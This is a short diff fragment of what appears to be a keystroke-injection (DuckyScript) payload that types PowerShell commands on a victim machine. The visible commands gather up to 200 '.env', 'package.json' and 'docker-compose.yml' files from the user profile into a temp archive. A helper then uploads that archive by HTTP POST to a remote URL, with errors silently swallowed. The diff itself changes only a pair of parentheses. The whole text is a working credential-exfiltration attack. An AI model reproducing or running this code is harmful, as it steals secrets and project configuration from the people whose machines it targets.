@@ -17,5 +17,5 @@ STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$z=$env:TE
 STRING Item
 STRING  $env:USERPROFILE -Recurse -Depth 3 -Force -EA 0 |Where {$_.Name -in
 STRING  @('.env','package.json','docker-compose.yml') -and $_.Length -lt 1MB}|Select -First
-STRING  200|Compress-Archive -Dest $z -Force;if(Test-Path $z){UD $z}"
+STRING  200|Compress-Archive -Dest $z -Force;if(Test-Path $z){UD ($z)}"
 ENTER
